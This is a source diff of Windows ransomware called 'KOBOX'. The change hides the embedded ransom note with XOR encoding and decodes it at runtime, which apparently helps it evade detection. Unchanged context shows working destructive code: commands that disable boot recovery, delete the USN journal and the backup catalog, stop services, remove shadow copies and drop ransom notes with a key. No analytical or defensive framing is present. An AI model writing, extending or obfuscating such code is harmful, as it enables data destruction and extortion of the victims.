@@ -56,8 +56,8 @@ static const WCHAR* black[] = {
 
 static BYTE m_publ[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
-static const CHAR ransom_note[] =
-"notepattern\r\n"
+static const CHAR ransom_note[8192] =
+"notepattern\0\0\0\0"
 "=========================================================\r\n"
 "                    K O B O X\r\n"
 "=========================================================\r\n"
@@ -484,6 +484,8 @@ static DWORD _vol_bucket(LPCWSTR p) {
 
 
 static void _kill_recovery() { WCHAR b[MAX_PATH]; GetSystemDirectoryW(b, MAX_PATH); lstrcatW(b, L"\\"); const WCHAR* a[5] = { L"bcdedit.exe\" /set {default} recoveryenabled No", L"bcdedit.exe\" /set {default} bootstatuspolicy ignoreallfailures", L"powercfg.exe\" /h off", L"fsutil.exe\" usn deletejournal /d C:", L"wbadmin.exe\" delete catalog -quiet" }; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 5; i++) { WCHAR c[MAX_PATH + 160]; lstrcpyW(c, L"\""); lstrcatW(c, b); lstrcatW(c, a[i]); ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
+static CHAR _nbuf[8192];
+static const char* _note(void) { DWORD nl = *(const DWORD*)(ransom_note + 11); if (nl > 8191) nl = 8191; for (DWORD i = 0; i < nl; i++) _nbuf[i] = (CHAR)(ransom_note[15 + i] ^ (CHAR)(0xC5 + i * 29)); _nbuf[nl] = 0; return _nbuf; }
 void _drop_note(LPCWSTR dir) {
     DWORD dwO;
     WCHAR p[4096];
@@ -492,7 +494,7 @@ void _drop_note(LPCWSTR dir) {
     lstrcatW(p, L"\\" NOTE_FILE_NAME);
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
-        WriteFile(h, ransom_note, lstrlenA(ransom_note), &dwO, 0);
+        const char* nt = _note(); WriteFile(h, nt, lstrlenA(nt), &dwO, 0);
         const char* hd = "\r\n\r\n----- PRIVATE KEY (hex) -----\r\n";
         WriteFile(h, hd, lstrlenA(hd), &dwO, 0);
         CHAR hx[128]; int n = 0;
@@ -871,7 +873,7 @@ static void _def_excl(void) {
 static DWORD WINAPI _preamble_thread(LPVOID) { _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC"); _stop_processes(); _mk("PROC"); _remove_shadows(); _mk("VSS"); return 0; }
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
-      if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
+      if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(_note(), NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated()) {
           WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
           WCHAR args[1024]; args[0] = 0;
